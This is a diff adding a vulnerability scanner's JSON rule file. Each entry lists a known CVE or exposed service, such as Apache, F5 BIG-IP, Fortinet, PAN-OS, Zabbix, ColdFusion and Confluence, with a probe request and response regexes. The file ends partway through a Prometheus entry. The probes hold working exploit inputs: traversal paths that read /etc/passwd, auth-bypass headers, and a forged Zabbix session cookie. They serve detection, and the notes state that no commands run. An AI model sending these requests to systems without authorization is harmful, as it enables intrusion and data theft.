@@ -1,0 +1,1217 @@
+{
+  "schemaVersion": 1,
+  "60519": {
+    "key": "vite",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "vite-client",
+        "name": "Vite Dev Server Client Exposed",
+        "path": "/@vite/client",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(@vite/client|vite/dist/client|import\\.meta\\.hot)",
+        "otherInfo": "The Vite development client is served. Exposed Vite dev servers have been actively exploited for RCE (CVE-2026-140097) and expose source files through /@fs/."
+      },
+      {
+        "ref": "vite-fs",
+        "name": "Vite /@fs/ File Serving Exposed",
+        "path": "/@fs/",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(vite|@fs|Content-Type)",
+        "otherInfo": "The Vite /@fs/ route responded. Verify whether arbitrary files can be read and whether the server is reachable outside localhost."
+      }
+    ]
+  },
+  "60521": {
+    "key": "starlette",
+    "risk": "low",
+    "confidence": "low",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "uvicorn-banner",
+        "name": "Possible Starlette/Uvicorn Server",
+        "path": "/",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)server:\\s*uvicorn",
+        "otherInfo": "Response header indicates Uvicorn/Starlette. CVE-2026-48710 path-confusion exposure depends on a vulnerable Starlette version; confirm version/config separately."
+      }
+    ]
+  },
+  "60527": {
+    "key": "axis",
+    "risk": "medium",
+    "confidence": "high",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "axis-services",
+        "name": "Apache Axis 1.x Services Listing Exposed",
+        "path": "/services",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(And now\\.\\.\\.\\s*Some Services|AdminService|axis/services)",
+        "otherInfo": "An Apache Axis 1.x service listing is reachable. This stack is end-of-life and affected by CVE-2026-90436; do not call admin services."
+      },
+      {
+        "ref": "axis-services-alt",
+        "name": "Apache Axis 1.x Services Listing Exposed (/axis)",
+        "path": "/axis/services",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(And now\\.\\.\\.\\s*Some Services|AdminService|axis/services)",
+        "otherInfo": "An Apache Axis 1.x service listing is reachable."
+      },
+      {
+        "ref": "axis-happyaxis",
+        "name": "Apache Axis HappyAxis Page Exposed",
+        "path": "/axis/happyaxis.jsp",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(Apache Axis|Happiness|happyaxis)",
+        "otherInfo": "The Apache Axis happyaxis.jsp page is reachable, confirming an exposed Axis 1.x stack."
+      }
+    ]
+  },
+  "60528": {
+    "key": "teamcity",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 288,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "teamcity-27198",
+        "name": "TeamCity Authentication Bypass (CVE-2024-27198)",
+        "path": "/hax",
+        "query": "jsp=/app/rest/server;.jsp",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)(application/xml|text/xml)",
+        "bodyRegex": "(?s)(?=.*buildNumber)(?=.*internalId)(?=.*server)",
+        "bodyNotRegex": "(?i)(Authentication required|login\\.html)",
+        "otherInfo": "The /hax;.jsp path returned TeamCity server XML without authentication, consistent with CVE-2024-27198."
+      }
+    ]
+  },
+  "60530": {
+    "key": "apachetraversal",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 22,
+    "wasc": 16,
+    "category": "injection",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "41773",
+        "name": "Apache HTTP Server 2.4.49 Path Traversal (CVE-2021-41773)",
+        "path": "/icons/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd",
+        "escapedPath": true,
+        "status": [
+          200
+        ],
+        "bodyRegex": "root:.*:0:0:",
+        "evidenceRegex": "root:[^\\r\\n]{0,80}",
+        "otherInfo": "A path traversal payload for CVE-2021-41773 returned /etc/passwd content."
+      },
+      {
+        "ref": "42013",
+        "name": "Apache HTTP Server 2.4.50 Path Traversal (CVE-2021-42013)",
+        "path": "/icons/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/etc/passwd",
+        "escapedPath": true,
+        "status": [
+          200
+        ],
+        "bodyRegex": "root:.*:0:0:",
+        "evidenceRegex": "root:[^\\r\\n]{0,80}",
+        "otherInfo": "A double-encoded path traversal payload for CVE-2021-42013 returned /etc/passwd content."
+      }
+    ]
+  },
+  "60531": {
+    "key": "f5",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 22,
+    "wasc": 16,
+    "category": "injection",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "tmui",
+        "name": "F5 BIG-IP TMUI Path Traversal (CVE-2020-5902)",
+        "path": "/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp",
+        "query": "fileName=/etc/f5-release",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(BIG-IP release|BIG-IP)",
+        "evidenceRegex": "(?i)BIG-IP[^\\r\\n]{0,80}",
+        "otherInfo": "Read-only traversal to /etc/f5-release confirmed the TMUI file read."
+      },
+      {
+        "ref": "icontrol",
+        "name": "F5 BIG-IP iControl REST Auth Bypass (CVE-2022-1388)",
+        "path": "/mgmt/tm/sys/version",
+        "status": [
+          200
+        ],
+        "headers": {
+          "Connection": "keep-alive, X-F5-Auth-Token",
+          "X-F5-Auth-Token": "a",
+          "Authorization": "Basic YWRtaW46"
+        },
+        "bodyRegex": "(?s)(?=.*(?:selfLink|kind))(?=.*(?:version|Version))",
+        "otherInfo": "The iControl REST version endpoint returned data with the CVE-2022-1388 bypass headers. No command was executed."
+      }
+    ]
+  },
+  "60532": {
+    "key": "ciscoasa",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 22,
+    "wasc": 16,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "3452",
+        "name": "Cisco ASA/FTD Path Traversal (CVE-2020-3452)",
+        "path": "/+CSCOT+/translation-table",
+        "query": "type=mst&textdomain=/%2bCSCOE%2b/portal_inc.lua&default-language&lang=../",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?s)(?=.*INTERNAL_PASSWORD_ENABLED)(?=.*CONF_VIRTUAL_KEYBOARD)",
+        "evidenceRegex": "INTERNAL_PASSWORD_ENABLED|CONF_VIRTUAL_KEYBOARD",
+        "otherInfo": "Read-only traversal returned the device portal_inc.lua source."
+      }
+    ]
+  },
+  "60533": {
+    "key": "weblogic",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 22,
+    "wasc": 16,
+    "category": "injection",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "14882",
+        "name": "Oracle WebLogic Console Path Traversal (CVE-2020-14882)",
+        "path": "/console/images/%252e%252e%252fconsole.portal",
+        "query": "_nfpb=true&_pageLabel=HomePage1",
+        "escapedPath": true,
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(ADMINCONSOLESESSION|WebLogic Server Administration Console|console\\.portal)",
+        "evidenceRegex": "(?i)(ADMINCONSOLESESSION|WebLogic[^<]{0,60})",
+        "otherInfo": "The encoded console traversal returned WebLogic console content."
+      }
+    ]
+  },
+  "60534": {
+    "key": "joomla",
+    "risk": "medium",
+    "confidence": "high",
+    "cwe": 284,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "23752",
+        "name": "Joomla! Webservice Config Disclosure (CVE-2023-23752)",
+        "path": "/api/index.php/v1/config/application",
+        "query": "public=true",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)(application/json|application/vnd\\.api\\+json)",
+        "bodyRegex": "(?s)(?=.*\"links\")(?=.*\"attributes\")",
+        "otherInfo": "The public Joomla webservice endpoint returned a JSON:API config object. Values are not included in this alert."
+      },
+      {
+        "ref": "23752-alt",
+        "name": "Joomla! Webservice Config Disclosure (CVE-2023-23752)",
+        "path": "/api/v1/config/application",
+        "query": "public=true",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)(application/json|application/vnd\\.api\\+json)",
+        "bodyRegex": "(?s)(?=.*\"links\")(?=.*\"attributes\")",
+        "otherInfo": "The public Joomla webservice endpoint returned a JSON:API config object."
+      }
+    ]
+  },
+  "60535": {
+    "key": "ivanti",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 287,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "46805",
+        "name": "Ivanti Connect Secure Auth Bypass (CVE-2023-46805)",
+        "path": "/api/v1/totp/user-backup-code/../../system/system-information",
+        "escapedPath": true,
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*build)(?=.*system-information)(?=.*software-inventory)",
+        "otherInfo": "The path-traversal auth bypass returned system-information JSON."
+      }
+    ]
+  },
+  "60536": {
+    "key": "screenconnect",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 288,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "1709",
+        "name": "ConnectWise ScreenConnect Auth Bypass (CVE-2024-1709)",
+        "path": "/SetupWizard.aspx/CrimsonRulesProbe",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?s)(?=.*SetupWizardPage)(?=.*ContentPanel SetupWizard)",
+        "otherInfo": "The ScreenConnect setup wizard page is reachable unauthenticated. No setup action was submitted."
+      }
+    ]
+  },
+  "60537": {
+    "key": "checkpoint",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 22,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "24919",
+        "name": "Check Point Quantum Gateway File Disclosure (CVE-2024-24919)",
+        "path": "/clients/MyCRL",
+        "method": "POST",
+        "body": "aCSHELL/../../../../../../../etc/passwd",
+        "contentType": "text/plain",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?s)(?=.*root:)(?=.*nobody:)",
+        "evidenceRegex": "root:[^\\r\\n]{0,60}",
+        "otherInfo": "Read-only traversal via /clients/MyCRL returned /etc/passwd markers."
+      }
+    ]
+  },
+  "60538": {
+    "key": "panos",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 306,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "0012",
+        "name": "Palo Alto PAN-OS Auth Bypass (CVE-2024-0012)",
+        "path": "/php/ztp_gate.php/.js.map",
+        "headers": {
+          "X-PAN-AUTHCHECK": "off"
+        },
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)PHPSESSID=",
+        "bodyRegex": "(?s)(?=.*Zero Touch Provisioning)(?=.*mainui\\.javascript)",
+        "otherInfo": "The PAN-OS management auth bypass returned the ZTP page with a session cookie."
+      }
+    ]
+  },
+  "60540": {
+    "key": "fortinet",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 288,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "40684",
+        "name": "Fortinet FortiOS/FortiProxy Auth Bypass (CVE-2022-40684)",
+        "path": "/api/v2/cmdb/system/admin",
+        "status": [
+          200
+        ],
+        "headers": {
+          "User-Agent": "Node.js",
+          "Forwarded": "by=\"[127.0.0.1]:1337\";for=\"[127.0.0.1]:1337\";proto=http;host=",
+          "X-Forwarded-Vdom": "root"
+        },
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*http_method)(?=.*ENC)",
+        "otherInfo": "The spoofed loopback Forwarded headers returned admin config JSON. Values are not included. GET only; no PUT was sent."
+      }
+    ]
+  },
+  "60541": {
+    "key": "confluencesetup",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 863,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "22518",
+        "name": "Confluence Setup-Restore Auth Bypass (CVE-2023-22518)",
+        "path": "/json/setup-restore.action",
+        "method": "POST",
+        "body": "------CrimsonRulesBoundary\r\nContent-Disposition: form-data; name=\"buildIndex\"\r\n\r\nfalse\r\n------CrimsonRulesBoundary\r\nContent-Disposition: form-data; name=\"file\"; filename=\"crimsonrules.zip\"\r\n\r\nnot-a-zip\r\n------CrimsonRulesBoundary\r\nContent-Disposition: form-data; name=\"edit\"\r\n\r\nUpload and import\r\n------CrimsonRulesBoundary--\r\n",
+        "contentType": "multipart/form-data; boundary=----CrimsonRulesBoundary",
+        "headers": {
+          "X-Atlassian-Token": "no-check"
+        },
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?s)(?=.*The zip file did not contain an entry)(?=.*exportDescriptor\\.properties)",
+        "otherInfo": "The invalid empty ZIP reached the setup-restore parser. No valid backup was uploaded and no restore occurred.",
+        "optIn": "allowUploadProbes"
+      }
+    ]
+  },
+  "60543": {
+    "key": "actuator",
+    "risk": "medium",
+    "confidence": "high",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "actuator-index",
+        "name": "Spring Boot Actuator Root Exposed",
+        "path": "/actuator",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/(?:vnd\\.spring-boot\\.actuator\\.v\\d\\+)?json",
+        "bodyRegex": "(?i)\"_links\"",
+        "otherInfo": "The Actuator index is exposed unauthenticated."
+      },
+      {
+        "ref": "env",
+        "name": "Spring Boot Actuator /env Exposed",
+        "path": "/actuator/env",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?i)propertySources",
+        "otherInfo": "Actuator environment properties are readable unauthenticated. Values are redacted from this alert."
+      },
+      {
+        "ref": "threaddump",
+        "name": "Spring Boot Actuator /threaddump Exposed",
+        "path": "/actuator/threaddump",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?i)\"threads\"",
+        "otherInfo": "Actuator thread dump is readable unauthenticated."
+      },
+      {
+        "ref": "mappings",
+        "name": "Spring Boot Actuator /mappings Exposed",
+        "path": "/actuator/mappings",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?i)\"mappings\"",
+        "otherInfo": "Actuator request mappings are readable unauthenticated."
+      },
+      {
+        "ref": "configprops",
+        "name": "Spring Boot Actuator /configprops Exposed",
+        "path": "/actuator/configprops",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?is)(?=.*\"beans\")(?=.*\"contexts\")",
+        "otherInfo": "Actuator configuration properties are readable unauthenticated."
+      },
+      {
+        "ref": "logfile",
+        "name": "Spring Boot Actuator /logfile Exposed",
+        "path": "/actuator/logfile",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)content-type:\\s*text/plain",
+        "bodyRegex": "(?i).+",
+        "otherInfo": "Actuator log file is readable unauthenticated. Content is not included."
+      },
+      {
+        "ref": "legacy-env",
+        "name": "Legacy Spring Boot /env Exposed",
+        "path": "/env",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?i)propertySources",
+        "minStrength": 2,
+        "otherInfo": "Legacy Actuator /env endpoint is exposed unauthenticated."
+      }
+    ]
+  },
+  "60544": {
+    "key": "h2console",
+    "risk": "medium",
+    "confidence": "high",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "h2-console",
+        "name": "H2 Database Console Exposure",
+        "path": "/h2-console/",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(H2 Console|login\\.jsp\\?jsessionid|H2 Database Engine)",
+        "otherInfo": "The H2 web console is reachable. Remote consoles can enable JNDI/RCE (CVE-2021-42392/CVE-2022-23221); no JNDI payload was sent."
+      },
+      {
+        "ref": "h2-login",
+        "name": "H2 Database Console Login Page Exposure",
+        "path": "/h2-console/login.jsp",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(H2 Console|login\\.jsp\\?jsessionid|H2 Database Engine)",
+        "otherInfo": "The H2 web console login page is reachable."
+      }
+    ]
+  },
+  "60545": {
+    "key": "elasticsearch",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 306,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "es-info",
+        "name": "Elasticsearch/OpenSearch Info API Exposed",
+        "path": "/",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*cluster_name)(?=.*\"version\")",
+        "otherInfo": "Elasticsearch/OpenSearch version information is exposed without authentication."
+      },
+      {
+        "ref": "es-health",
+        "name": "Elasticsearch/OpenSearch Cluster Health Exposed",
+        "path": "/_cluster/health",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*cluster_name)(?=.*\"status\")",
+        "otherInfo": "The cluster health API is readable without authentication. No index or document data was fetched."
+      }
+    ]
+  },
+  "60546": {
+    "key": "dockerapi",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 306,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "docker-ping",
+        "name": "Docker Engine API Ping Exposed",
+        "path": "/_ping",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)(Api-Version|Docker-Experimental)",
+        "bodyRegex": "(?i)^OK\\s*$",
+        "otherInfo": "Docker Engine API ping responded with Docker headers."
+      },
+      {
+        "ref": "docker-version",
+        "name": "Docker Engine API Version Exposed",
+        "path": "/version",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*ApiVersion)(?=.*MinAPIVersion)",
+        "otherInfo": "Docker Engine API version endpoint is readable. No container/image operations were attempted."
+      }
+    ]
+  },
+  "60547": {
+    "key": "kubernetes",
+    "risk": "medium",
+    "confidence": "medium",
+    "cwe": 306,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "k8s-namespaces",
+        "name": "Kubernetes API Anonymous Namespace Listing",
+        "path": "/api/v1/namespaces",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*\"kind\"\\s*:\\s*\"NamespaceList\")(?=.*\"items\")",
+        "otherInfo": "The Kubernetes API returned a NamespaceList without authentication. Only the count/structure was inspected.",
+        "minStrength": 1
+      }
+    ]
+  },
+  "60548": {
+    "key": "graphql",
+    "risk": "low",
+    "confidence": "high",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "graphql-introspection",
+        "name": "GraphQL Introspection Enabled (/graphql)",
+        "path": "/graphql",
+        "method": "POST",
+        "body": "{\"query\":\"{__schema{queryType{name}}}\"}",
+        "contentType": "application/json",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*__schema)(?=.*queryType)",
+        "otherInfo": "GraphQL introspection returned schema metadata. No full schema or mutation was requested."
+      },
+      {
+        "ref": "graphql-api-introspection",
+        "name": "GraphQL Introspection Enabled (/api/graphql)",
+        "path": "/api/graphql",
+        "method": "POST",
+        "body": "{\"query\":\"{__schema{queryType{name}}}\"}",
+        "contentType": "application/json",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*__schema)(?=.*queryType)",
+        "otherInfo": "GraphQL introspection returned schema metadata at /api/graphql."
+      }
+    ]
+  },
+  "60550": {
+    "key": "zabbix",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 290,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "23131",
+        "name": "Zabbix SAML SSO Auth Bypass (CVE-2022-23131)",
+        "path": "/zabbix/index_sso.php",
+        "status": [
+          302
+        ],
+        "headers": {
+          "Cookie": "zbx_session=eyJzYW1sX2RhdGEiOnsidXNlcm5hbWVfYXR0cmlidXRlIjoiQWRtaW4ifSwic2Vzc2lvbmlkIjoiIiwic2lnbiI6IiJ9"
+        },
+        "headerRegex": "(?i)location:\\s*zabbix\\.php\\?action=dashboard\\.view",
+        "otherInfo": "The forged zbx_session cookie redirected to the Zabbix dashboard."
+      },
+      {
+        "ref": "23131-alt",
+        "name": "Zabbix SAML SSO Auth Bypass (CVE-2022-23131)",
+        "path": "/index_sso.php",
+        "status": [
+          302
+        ],
+        "headers": {
+          "Cookie": "zbx_session=eyJzYW1sX2RhdGEiOnsidXNlcm5hbWVfYXR0cmlidXRlIjoiQWRtaW4ifSwic2Vzc2lvbmlkIjoiIiwic2lnbiI6IiJ9"
+        },
+        "headerRegex": "(?i)location:\\s*zabbix\\.php\\?action=dashboard\\.view",
+        "otherInfo": "The forged zbx_session cookie redirected to the Zabbix dashboard."
+      }
+    ]
+  },
+  "60551": {
+    "key": "openfire",
+    "risk": "high",
+    "confidence": "medium",
+    "cwe": 22,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "32315",
+        "name": "Openfire Admin Console Path Traversal (CVE-2023-32315)",
+        "path": "/setup/setup-s/%u002e%u002e/%u002e%u002e/log.jsp",
+        "escapedPath": true,
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?s)(?=.*openfire\\.log)(?=.*org\\.jivesoftware\\.)",
+        "otherInfo": "The setup path traversal returned the Openfire log page. Log content is not included."
+      }
+    ]
+  },
+  "60552": {
+    "key": "coldfusion",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 284,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "26360",
+        "name": "Adobe ColdFusion File Read (CVE-2023-26360)",
+        "path": "/CFIDE/wizards/common/utils.cfc",
+        "query": "method=wizardHash&inPassword=foo&_cfclient=true&returnFormat=wddx",
+        "method": "POST",
+        "body": "_variables={\"about\":{\"_metadata\":{\"classname\":\"../../../../../../../../../../../etc/passwd\"},\"_variables\":{}}}",
+        "contentType": "application/x-www-form-urlencoded",
+        "status": [
+          200
+        ],
+        "bodyRegex": "root:.*:0:0:",
+        "evidenceRegex": "root:[^\\r\\n]{0,80}",
+        "otherInfo": "Read-only ColdFusion wizard request returned /etc/passwd markers."
+      }
+    ]
+  },
+  "60553": {
+    "key": "goanywhere",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 425,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "0204",
+        "name": "Fortra GoAnywhere MFT Auth Bypass (CVE-2024-0204)",
+        "path": "/goanywhere/images/..;/wizard/InitialAccountSetup.xhtml",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?is)(?=.*Create an administrator account)(?=.*goanywhere)",
+        "otherInfo": "The GoAnywhere initial account setup wizard is reachable unauthenticated. No account was created."
+      }
+    ]
+  },
+  "60554": {
+    "key": "forgerock",
+    "risk": "high",
+    "confidence": "medium",
+    "cwe": 22,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "35464",
+        "name": "ForgeRock OpenAM Path Traversal (CVE-2021-35464)",
+        "path": "/openam/oauth2/..;/ccversion/Version",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)set-cookie:\\s*JSESSIONID=",
+        "bodyRegex": "(?i)(Version Information|ccversion/Masthead)",
+        "otherInfo": "The pre-auth path traversal reached the ccversion page. No jato.pageSession deserialization payload was sent."
+      }
+    ]
+  },
+  "60555": {
+    "key": "arcadyan",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 22,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "20090",
+        "name": "Arcadyan/Buffalo Router Path Traversal (CVE-2021-20090)",
+        "path": "/images/..%2finfo.html",
+        "escapedPath": true,
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?s)(?=.*URLToken\\(cgi_path\\))(?=.*pppoe)(?=.*wan)",
+        "otherInfo": "The router info page was reachable through the path traversal."
+      }
+    ]
+  },
+  "60556": {
+    "key": "jolokia",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 306,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "jolokia-version",
+        "name": "Jolokia JMX Agent Exposed",
+        "path": "/jolokia/version",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*agent)(?=.*protocol)",
+        "otherInfo": "Jolokia version endpoint is exposed unauthenticated. No MBean operation was invoked."
+      }
+    ]
+  },
+  "60558": {
+    "key": "apidocs",
+    "risk": "low",
+    "confidence": "high",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "swagger-ui",
+        "name": "Swagger UI Exposed",
+        "path": "/swagger-ui.html",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(swagger-ui|Swagger UI)",
+        "otherInfo": "Swagger UI is exposed.",
+        "minStrength": 1
+      },
+      {
+        "ref": "swagger-ui-index",
+        "name": "Swagger UI Exposed",
+        "path": "/swagger-ui/index.html",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(swagger-ui|Swagger UI)",
+        "otherInfo": "Swagger UI is exposed.",
+        "minStrength": 1
+      },
+      {
+        "ref": "swagger-ui-root",
+        "name": "Swagger UI Exposed",
+        "path": "/swagger-ui/",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(swagger-ui|Swagger UI)",
+        "otherInfo": "Swagger UI is exposed.",
+        "minStrength": 1
+      },
+      {
+        "ref": "openapi-v2",
+        "name": "OpenAPI/Swagger JSON Exposed",
+        "path": "/v2/api-docs",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=(?:.*\"swagger\"|.*\"openapi\"))(?=.*\"paths\")",
+        "otherInfo": "Swagger/OpenAPI document is exposed.",
+        "minStrength": 1
+      },
+      {
+        "ref": "openapi-v3",
+        "name": "OpenAPI/Swagger JSON Exposed",
+        "path": "/v3/api-docs",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=(?:.*\"swagger\"|.*\"openapi\"))(?=.*\"paths\")",
+        "otherInfo": "Swagger/OpenAPI document is exposed.",
+        "minStrength": 1
+      },
+      {
+        "ref": "openapi-json",
+        "name": "OpenAPI JSON Exposed",
+        "path": "/openapi.json",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=(?:.*\"swagger\"|.*\"openapi\"))(?=.*\"paths\")",
+        "otherInfo": "OpenAPI document is exposed.",
+        "minStrength": 1
+      },
+      {
+        "ref": "api-docs",
+        "name": "API Docs JSON Exposed",
+        "path": "/api-docs",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=(?:.*\"swagger\"|.*\"openapi\"))(?=.*\"paths\")",
+        "otherInfo": "API docs document is exposed.",
+        "minStrength": 1
+      },
+      {
+        "ref": "redoc",
+        "name": "ReDoc API Documentation Exposed",
+        "path": "/redoc",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)redoc",
+        "otherInfo": "ReDoc API documentation is exposed.",
+        "minStrength": 1
+      }
+    ]
+  },
+  "60559": {
+    "key": "jenkins",
+    "risk": "high",
+    "confidence": "high",
+    "cwe": 306,
+    "wasc": 13,
+    "category": "access_control",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "script-console",
+        "name": "Jenkins Script Console Exposed",
+        "path": "/script",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(Script Console|Groovy)",
+        "bodyNotRegex": "(?i)(sign in|login)",
+        "otherInfo": "The Jenkins script console is reachable without authentication. No Groovy script was submitted."
+      },
+      {
+        "ref": "script-console-context",
+        "name": "Jenkins Script Console Exposed (context path)",
+        "path": "/jenkins/script",
+        "status": [
+          200
+        ],
+        "bodyRegex": "(?i)(Script Console|Groovy)",
+        "bodyNotRegex": "(?i)(sign in|login)",
+        "otherInfo": "The Jenkins script console is reachable without authentication."
+      }
+    ]
+  },
+  "60560": {
+    "key": "prometheus",
+    "risk": "low",
+    "confidence": "high",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "metrics",
